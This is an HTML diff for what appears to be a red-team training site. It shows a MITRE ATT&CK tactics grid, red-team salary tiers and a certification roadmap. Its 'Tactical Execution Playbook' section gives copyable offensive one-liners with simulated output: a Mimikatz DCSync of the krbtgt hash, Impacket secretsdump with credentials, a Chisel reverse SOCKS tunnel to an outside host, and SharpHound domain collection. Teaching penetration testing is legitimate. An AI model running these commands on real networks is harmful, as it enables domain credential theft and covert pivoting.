+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1204 User Exec
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1047 WMI Exec
+            </div>
+</div>
+</div>
+<!-- Tactic 5: Persistence -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Persistence</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0003</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1547 Boot Startup
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1543 Create Service
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1053 Sched Task
+            </div>
+</div>
+</div>
+<!-- Tactic 6: Privilege Escalation -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-error-container/30 text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-error block truncate">Priv Esc</span>
+<span class="font-code-md text-code-md text-error block text-[10px]">TA0004</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1068 Exploit Priv
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1548 Abuse Elev
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1134 Token Manip
+            </div>
+</div>
+</div>
+<!-- Tactic 7: Defense Evasion -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Evasion</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0005</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1562 Impair Def
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1055 Proc Inject
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1027 Obfuscated
+            </div>
+</div>
+</div>
+<!-- Tactic 8: Cred Access -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-secondary-container/20 text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-secondary-fixed block truncate">Cred Access</span>
+<span class="font-code-md text-code-md text-secondary-fixed block text-[10px]">TA0006</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-secondary-fixed cursor-pointer transition-colors">
+              T1003 OS Dump
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-secondary-fixed cursor-pointer transition-colors">
+              T1558 Steal Ticket
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-secondary-fixed cursor-pointer transition-colors">
+              T1555 Cred Vault
+            </div>
+</div>
+</div>
+<!-- Tactic 9: Discovery -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Discovery</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0007</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1087 Account Disc
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1069 Group Disc
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1018 Remote Sys
+            </div>
+</div>
+</div>
+<!-- Tactic 10: Lateral -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Lateral Move</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0008</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1021 Remote Serv
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1550 Use Alt Auth
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1570 Lat Transfer
+            </div>
+</div>
+</div>
+<!-- Tactic 11: Exfiltration -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Exfiltration</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0010</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1041 Exfil Over C2
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1048 Alt Protocol
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1567 Exfil Cloud
+            </div>
+</div>
+</div>
+</div>
+</div>
+</section>
+<!-- Live Adversary Emulation Playbook & Command Cheat Sheets -->
+<section class="w-full px-margin py-space-xl flex flex-col gap-space-lg">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-sm">
+<div class="flex flex-col gap-1">
+<span class="font-label-xs text-label-xs uppercase tracking-widest text-secondary-fixed font-bold">LIVE WEAPONIZED SHELL COMMANDS</span>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold tracking-tight">Tactical Execution Playbook</h2>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+          Production verified one-liners with copy actions and simulated telemetry outputs.
+        </p>
+</div>
+<div class="flex items-center gap-space-xs">
+<span class="px-2 py-1 rounded bg-surface-container-high text-on-surface-variant font-label-xs text-label-xs">5 EXPLOIT MODULES READY</span>
+</div>
+</div>
+<div class="grid grid-cols-1 lg:grid-cols-2 gap-space-md">
+<!-- Snippet 1: Mimikatz DCSync -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col gap-space-sm shadow-xl">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="w-2 h-2 rounded-full bg-error"></span>
+<span class="font-label-xs text-label-xs font-bold text-error uppercase">MIMIKATZ // DCSYNC KRBTGT HASH HARVEST</span>
+</div>
+<button class="px-space-xs py-0.5 rounded bg-surface-container text-on-surface-variant hover:text-primary font-label-xs text-label-xs uppercase transition-colors" onclick="navigator.clipboard.writeText('privilege::debug\nlsadump::dcsync /domain:corp.internal /user:krbtgt'); this.innerText='COPIED!';">
+            Copy One-Liner
+          </button>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-lowest font-code-md text-code-md text-primary overflow-x-auto">
+<code>privilege::debug<br/>lsadump::dcsync /domain:corp.internal /user:krbtgt</code>
+</div>
+<div class="p-space-xs rounded bg-surface-container/60 text-body-sm text-outline-variant font-code-md text-code-md text-[12px]">
+<span class="text-secondary-fixed font-bold">[+] Output Preview:</span> User : krbtgt [502] | Hash NTLM: 9e32a02b781fbc9c09930fecf31cfa7d -&gt; Golden Ticket Generation Available.
+        </div>
+</div>
+<!-- Snippet 2: Impacket secretsdump -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col gap-space-sm shadow-xl">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="w-2 h-2 rounded-full bg-primary-container"></span>
+<span class="font-label-xs text-label-xs font-bold text-primary uppercase">IMPACKET // REMOTE SAM &amp; LSA EXTRACTION</span>
+</div>
+<button class="px-space-xs py-0.5 rounded bg-surface-container text-on-surface-variant hover:text-primary font-label-xs text-label-xs uppercase transition-colors" onclick="navigator.clipboard.writeText('secretsdump.py corp.internal/da_admin:\'Pass123\'@10.10.10.150 -just-dc-ntlm'); this.innerText='COPIED!';">
+            Copy One-Liner
+          </button>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-lowest font-code-md text-code-md text-primary overflow-x-auto">
+<code>secretsdump.py corp.internal/da_admin:'Pass123'@10.10.10.150 -just-dc-ntlm</code>
+</div>
+<div class="p-space-xs rounded bg-surface-container/60 text-body-sm text-outline-variant font-code-md text-code-md text-[12px]">
+<span class="text-secondary-fixed font-bold">[+] Output Preview:</span> [*] Dumping Domain Credentials (DRSUAPI) | Administrator:500:aad3b4...:31d6cf...:::
+        </div>
+</div>
+<!-- Snippet 3: Chisel Port Forwarding -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col gap-space-sm shadow-xl">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="w-2 h-2 rounded-full bg-secondary-fixed"></span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed uppercase">CHISEL // REVERSE SOCKS5 TUNNEL THROUGH EGRESS</span>
+</div>
+<button class="px-space-xs py-0.5 rounded bg-surface-container text-on-surface-variant hover:text-primary font-label-xs text-label-xs uppercase transition-colors" onclick="navigator.clipboard.writeText('chisel client 192.168.45.20:8000 R:socks &amp;'); this.innerText='COPIED!';">
+            Copy One-Liner
+          </button>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-lowest font-code-md text-code-md text-primary overflow-x-auto">
+<code># Target Victim Node:<br/>./chisel client 192.168.45.20:8000 R:socks &amp;</code>
+</div>
+<div class="p-space-xs rounded bg-surface-container/60 text-body-sm text-outline-variant font-code-md text-code-md text-[12px]">
+<span class="text-secondary-fixed font-bold">[+] Output Preview:</span> Connected to 192.168.45.20:8000 (socks5). Pivot established via proxychains 127.0.0.1:1080.
+        </div>
+</div>
+<!-- Snippet 4: SharpHound Ingest -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col gap-space-sm shadow-xl">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="w-2 h-2 rounded-full bg-tertiary-fixed"></span>
+<span class="font-label-xs text-label-xs font-bold text-tertiary-fixed uppercase">SHARPHOUND // STEALTH MEMORY INGESTION</span>
+</div>
+<button class="px-space-xs py-0.5 rounded bg-surface-container text-on-surface-variant hover:text-primary font-label-xs text-label-xs uppercase transition-colors" onclick="navigator.clipboard.writeText('Invoke-BloodHound -CollectionMethod All -ExcludeDCs -OutputDirectory C:\\Windows\\Temp'); this.innerText='COPIED!';">
+            Copy One-Liner
+          </button>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-lowest font-code-md text-code-md text-primary overflow-x-auto">
+<code>Invoke-BloodHound -CollectionMethod All -ExcludeDCs -OutputDirectory C:\Windows\Temp</code>
+</div>
+<div class="p-space-xs rounded bg-surface-container/60 text-body-sm text-outline-variant font-code-md text-code-md text-[12px]">
+<span class="text-secondary-fixed font-bold">[+] Output Preview:</span> Status: Collected 1,204 objects, 42 Domain Admins, 18 ACL shortpaths. Archive: 20250228_BloodHound.zip.
+        </div>
+</div>
+</div>
+</section>
+<!-- Tactical Operator Roles & Career Matrix -->
+<section class="w-full px-margin py-space-xl bg-surface-container-low flex flex-col gap-space-lg shadow-inner">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-sm">
+<div class="flex flex-col gap-1">
+<span class="font-label-xs text-label-xs uppercase tracking-widest text-primary font-bold">PROFESSIONAL SPECIALIZATION</span>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold tracking-tight">Red Team Career Progression &amp; Compensation</h2>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+          Empirical salary benchmarks, required industry certifications, and day-one capability baselines.
+        </p>
+</div>
+<div class="flex items-center gap-space-xs">
+<span class="px-2.5 py-1 rounded bg-surface-container-highest text-secondary-fixed font-label-xs text-label-xs font-bold">2025 INDUSTRY COMPILATION</span>
+</div>
+</div>
+<!-- Career Matrix Table / Bento Grid -->
+<div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-5 gap-space-md">
+<!-- Role 1 -->
+<div class="p-space-md rounded-xl bg-surface-container flex flex-col justify-between shadow-md">
+<div class="flex flex-col gap-space-xs">
+<span class="font-label-xs text-label-xs uppercase text-outline">TIER 1 ENTRY</span>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Junior Pen Tester</h3>
+<div class="my-space-xs p-space-xs rounded bg-surface-container-lowest">
+<span class="font-label-xs text-label-xs text-outline block">COMPENSATION</span>
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">$85,000 - $110,000</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Execution of basic network and web scans, vulnerability validation, report writing, and initial privilege checks.
+          </p>
+<div class="mt-space-xs flex flex-wrap gap-1">
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">eJPT</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">Security+</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">PNPT</span>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm">
+<span class="font-label-xs text-label-xs text-outline">XP EXPECTATION: 1-2 YEARS</span>
+</div>
+</div>
+<!-- Role 2 -->
+<div class="p-space-md rounded-xl bg-surface-container flex flex-col justify-between shadow-md">
+<div class="flex flex-col gap-space-xs">
+<span class="font-label-xs text-label-xs uppercase text-primary">TIER 2 MID</span>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Mid Pentester</h3>
+<div class="my-space-xs p-space-xs rounded bg-surface-container-lowest">
+<span class="font-label-xs text-label-xs text-outline block">COMPENSATION</span>
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">$115,000 - $145,000</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Independent external/internal tests, custom script writing, standard Active Directory compromise, API exploitation.
+          </p>
+<div class="mt-space-xs flex flex-wrap gap-1">
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-secondary-fixed font-label-xs text-label-xs font-bold">OSCP</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">CPTS</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">CRTP</span>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm">
+<span class="font-label-xs text-label-xs text-outline">XP EXPECTATION: 3-5 YEARS</span>
+</div>
+</div>
+<!-- Role 3 -->
+<div class="p-space-md rounded-xl bg-surface-container flex flex-col justify-between shadow-md">
+<div class="flex flex-col gap-space-xs">
+<span class="font-label-xs text-label-xs uppercase text-error font-bold">TIER 3 SENIOR</span>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Senior Red Teamer</h3>
+<div class="my-space-xs p-space-xs rounded bg-surface-container-lowest">
+<span class="font-label-xs text-label-xs text-outline block">COMPENSATION</span>
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">$150,000 - $190,000</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Full-scope stealth red teaming, C2 deployment, cross-domain pivoting, defensive evasion, and purple team debriefs.
+          </p>
+<div class="mt-space-xs flex flex-wrap gap-1">
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-error font-label-xs text-label-xs font-bold">CRTO</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">OSEP</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">CRTE</span>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm">
+<span class="font-label-xs text-label-xs text-outline">XP EXPECTATION: 5-8 YEARS</span>
+</div>
+</div>
+<!-- Role 4 -->
+<div class="p-space-md rounded-xl bg-surface-container flex flex-col justify-between shadow-md">
+<div class="flex flex-col gap-space-xs">
+<span class="font-label-xs text-label-xs uppercase text-tertiary-fixed font-bold">TIER 4 ELITE</span>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Exploit Developer</h3>
+<div class="my-space-xs p-space-xs rounded bg-surface-container-lowest">
+<span class="font-label-xs text-label-xs text-outline block">COMPENSATION</span>
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">$180,000 - $225,000</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Reverse engineering, memory corruption (stack/heap overflows), ROP chains, kernel driver exploits, and 0-day R&amp;D.
+          </p>
+<div class="mt-space-xs flex flex-wrap gap-1">
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-tertiary-fixed font-label-xs text-label-xs font-bold">OSED</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">OSCE3</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">GXPN</span>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm">
+<span class="font-label-xs text-label-xs text-outline">XP EXPECTATION: 6+ YEARS</span>
+</div>
+</div>
+<!-- Role 5 -->
+<div class="p-space-md rounded-xl bg-surface-container flex flex-col justify-between shadow-md">
+<div class="flex flex-col gap-space-xs">
+<span class="font-label-xs text-label-xs uppercase text-secondary-fixed font-bold">TIER 5 ARCHITECT</span>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Lead Emulation Architect</h3>
+<div class="my-space-xs p-space-xs rounded bg-surface-container-lowest">
+<span class="font-label-xs text-label-xs text-outline block">COMPENSATION</span>
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">$210,000 - $260,000+</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Campaign direction, APT campaign mirroring, executive threat modeling, adversary automation frameworks.
+          </p>
+<div class="mt-space-xs flex flex-wrap gap-1">
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-secondary-fixed font-label-xs text-label-xs font-bold">OSMR</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">CRTL</span>
+<span class="px-2 py-0.5 rounded bg-surface-container-highest text-primary font-label-xs text-label-xs">CISSP</span>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm">
+<span class="font-label-xs text-label-xs text-outline">XP EXPECTATION: 8+ YEARS</span>
+</div>
+</div>
+</div>
+</section>
+<!-- Certification Matrix & Offensive Progression Roadmap -->
+<section class="w-full px-margin py-space-xl flex flex-col gap-space-lg">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-sm">
+<div class="flex flex-col gap-1">
+<span class="font-label-xs text-label-xs uppercase tracking-widest text-primary font-bold">ACCREDITATION RUNWAY</span>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold tracking-tight">Offensive Security Certification Roadmap</h2>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+          Structured progression ladder from tactical entry to evasive adversary master.
+        </p>
+</div>
+<div class="flex items-center gap-space-xs font-label-xs text-label-xs text-on-surface-variant">
+<span>Updated Q1 2025 Specs</span>
+</div>
+</div>
+<!-- Visual Stepper / Roadmap Chain -->
+<div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-4 gap-space-md">
+<!-- Cert 1: OSCP -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col justify-between shadow-lg relative">
+<div class="flex flex-col gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="px-2.5 py-1 rounded bg-primary-container text-on-primary font-label-xs text-label-xs font-bold">STAGE 01</span>
+<span class="font-label-xs text-label-xs text-outline">EST. 3-6 MOS</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">OSCP (PEN-200)</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            OffSec Certified Professional. The foundational industry standard benchmark verifying practical 24-hour hands-on network compromise.
+          </p>
+<div class="flex flex-col gap-1 mt-space-xs">
+<div class="flex justify-between font-label-xs text-label-xs text-outline">
+<span>Difficulty Level:</span>
+<span class="text-primary font-bold">7.5 / 10</span>
+</div>
+<div class="w-full h-1.5 rounded-full bg-surface-container-highest overflow-hidden">
+<div class="w-[75%] h-full bg-primary-container"></div>
+</div>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between text-body-sm">
+<span class="font-code-md text-code-md text-outline">Exam: 24h + 24h Report</span>
+<span class="font-label-xs text-label-xs text-secondary-fixed">GOLD STANDARD</span>
+</div>
+</div>
+<!-- Cert 2: CRTO -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col justify-between shadow-lg relative">
+<div class="flex flex-col gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="px-2.5 py-1 rounded bg-secondary-container text-on-secondary font-label-xs text-label-xs font-bold">STAGE 02</span>
+<span class="font-label-xs text-label-xs text-outline">EST. 2-4 MOS</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">CRTO (Zero-Point)</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Certified Red Team Operator. Direct operational mastery of Cobalt Strike, Active Directory abuse paths, and Microsoft Defender bypasses.
+          </p>
+<div class="flex flex-col gap-1 mt-space-xs">
+<div class="flex justify-between font-label-xs text-label-xs text-outline">
+<span>Difficulty Level:</span>
+<span class="text-secondary-fixed font-bold">8.2 / 10</span>
+</div>
+<div class="w-full h-1.5 rounded-full bg-surface-container-highest overflow-hidden">
+<div class="w-[82%] h-full bg-secondary-fixed"></div>
+</div>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between text-body-sm">
+<span class="font-code-md text-code-md text-outline">Exam: 48h Live C2 Lab</span>
+<span class="font-label-xs text-label-xs text-primary-fixed">TACTICAL VALUE</span>
+</div>
+</div>
+<!-- Cert 3: OSEP -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col justify-between shadow-lg relative">
+<div class="flex flex-col gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="px-2.5 py-1 rounded bg-error-container text-error font-label-xs text-label-xs font-bold">STAGE 03</span>
+<span class="font-label-xs text-label-xs text-outline">EST. 4-6 MOS</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">OSEP (PEN-300)</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            OffSec Experienced Penetration Tester. Custom process injection, AMSI/AppLocker bypasses, advanced Linux/Windows evasion tradecraft.
+          </p>
+<div class="flex flex-col gap-1 mt-space-xs">
+<div class="flex justify-between font-label-xs text-label-xs text-outline">
+<span>Difficulty Level:</span>
+<span class="text-error font-bold">9.0 / 10</span>
+</div>
+<div class="w-full h-1.5 rounded-full bg-surface-container-highest overflow-hidden">
+<div class="w-[90%] h-full bg-error"></div>
+</div>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between text-body-sm">
+<span class="font-code-md text-code-md text-outline">Exam: 48h Secret Objectives</span>
+<span class="font-label-xs text-label-xs text-error">ADVANCED EVASION</span>
+</div>
+</div>
+<!-- Cert 4: CRTE / CRTL -->
+<div class="rounded-xl bg-surface-container-low p-space-md flex flex-col justify-between shadow-lg relative">
+<div class="flex flex-col gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="px-2.5 py-1 rounded bg-tertiary-container text-on-tertiary-container font-label-xs text-label-xs font-bold">STAGE 04</span>
+<span class="font-label-xs text-label-xs text-outline">EST. 4-8 MOS</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">CRTE / CRTL Master</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Certified Red Team Expert &amp; Lead. Multi-forest forest trusts, cross-realm Kerberos delegation, Azure AD hybrid attacks, and full purple response.
+          </p>
+<div class="flex flex-col gap-1 mt-space-xs">
+<div class="flex justify-between font-label-xs text-label-xs text-outline">
+<span>Difficulty Level:</span>
+<span class="text-tertiary-fixed font-bold">9.7 / 10</span>
+</div>
+<div class="w-full h-1.5 rounded-full bg-surface-container-highest overflow-hidden">
+<div class="w-[97%] h-full bg-tertiary-fixed-dim"></div>
+</div>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between text-body-sm">
+<span class="font-code-md text-code-md text-outline">Exam: Multi-Forest Attack</span>
+<span class="font-label-xs text-label-xs text-tertiary-fixed">PINNACLE</span>
+</div>
+</div>
+</div>
+</section>
+<!-- Interactive Terminal Access Callout Banner -->
+<section class="w-full px-margin py-space-xl">
+<div class="rounded-2xl bg-gradient-to-r from-surface-container-lowest via-surface-container-low to-surface-container-lowest p-space-xl flex flex-col md:flex-row items-center justify-between gap-space-lg shadow-2xl relative overflow-hidden">
+<div class="absolute -right-10 -bottom-10 w-96 h-96 bg-primary-container/5 rounded-full blur-3xl pointer-events-none"></div>
+<div class="flex flex-col gap-space-xs max-w-2xl relative z-10">
+<div class="flex items-center gap-space-xs">
+<span class="h-2 w-2 rounded-full bg-secondary-fixed animate-ping"></span>
+<span class="font-label-xs text-label-xs text-secondary-fixed uppercase tracking-widest font-bold">INTERACTIVE CYBER RANGE AVAILABLE</span>
+</div>
+<h2 class="font-headline-xl text-headline-xl text-primary font-bold tracking-tight">Deploy Isolated Offensive Range Container</h2>
+<p class="font-body-md text-body-md text-on-surface-variant">
+          Spin up an isolated Kali Linux / Parrot OS cloud environment fully provisioned with Metasploit Pro, BloodHound CE, Impacket, and targeted vulnerable Active Directory forests.
+        </p>
+</div>
+<div class="flex flex-col sm:flex-row items-center gap-space-sm shrink-0 relative z-10 w-full md:w-auto">
+<button class="w-full sm:w-auto px-space-lg py-space-sm rounded-lg bg-primary-container text-on-primary font-label-md text-label-md uppercase font-bold tracking-wider shadow-[0_0_20px_rgba(0,243,255,0.4)] hover:shadow-[0_0_30px_rgba(0,243,255,0.7)] hover:bg-primary transition-all flex items-center justify-center gap-space-xs">
+<span class="material-symbols-outlined text-[18px]">terminal</span>
+<span>Launch Web Shell</span>
+</button>
+<button class="w-full sm:w-auto px-space-md py-space-sm rounded-lg bg-surface-container text-on-surface hover:text-primary font-label-md text-label-md uppercase tracking-wider transition-colors flex items-center justify-center gap-space-xs">
+<span class="material-symbols-outlined text-[18px]">vpn_key</span>
+<span>Download OpenVPN File</span>
+</button>
+</div>
+</div>
+</section>
+</div></main><footer class="w-full bg-surface-container-lowest shadow-[0_-4px_30px_rgba(0,0,0,0.6)] mt-space-xl"><div class="w-full bg-surface-container-low px-margin py-space-sm flex flex-wrap items-center justify-between gap-space-md"><div class="flex items-center gap-space-md"><div class="flex items-center gap-space-xs"><span class="font-label-xs text-label-xs uppercase text-outline">DEFCON STATUS</span><span class="px-2 py-0.5 rounded font-label-xs text-label-xs font-bold bg-error text-on-error">DEFCON 3</span></div><div class="hidden md:flex items-center gap-space-xs text-on-surface-variant font-code-md text-code-md"><span class="material-symbols-outlined text-[16px] text-secondary-fixed">sensors</span><span class="font-label-xs text-label-xs text-secondary-fixed">FEED LIVE:</span><span class="font-body-sm text-body-sm text-on-surface-variant truncate max-w-md">Active exploit detected CVE-2025-1049 (Zero-Day Apache Vector) | Node 04 Mitigated</span></div></div><div class="flex items-center gap-space-md"><span class="font-label-xs text-label-xs text-on-surface-variant">LATENCY: 14ms</span><span class="font-label-xs text-label-xs text-secondary-fixed">ENCRYPTION: AES-256-GCM</span></div></div><div class="w-full px-margin py-space-xl grid grid-cols-1 md:grid-cols-2 lg:grid-cols-5 gap-space-xl"><div class="lg:col-span-2 flex flex-col gap-space-md"><div class="flex items-center gap-space-xs"><span class="font-headline-sm text-headline-sm tracking-wider text-primary font-bold">KATAKSH</span><span class="font-headline-sm text-headline-sm text-outline-variant font-light">//</span><span class="font-headline-sm text-headline-sm tracking-wider text-on-surface font-semibold">CYBERTECH</span></div><p class="font-body-md text-body-md 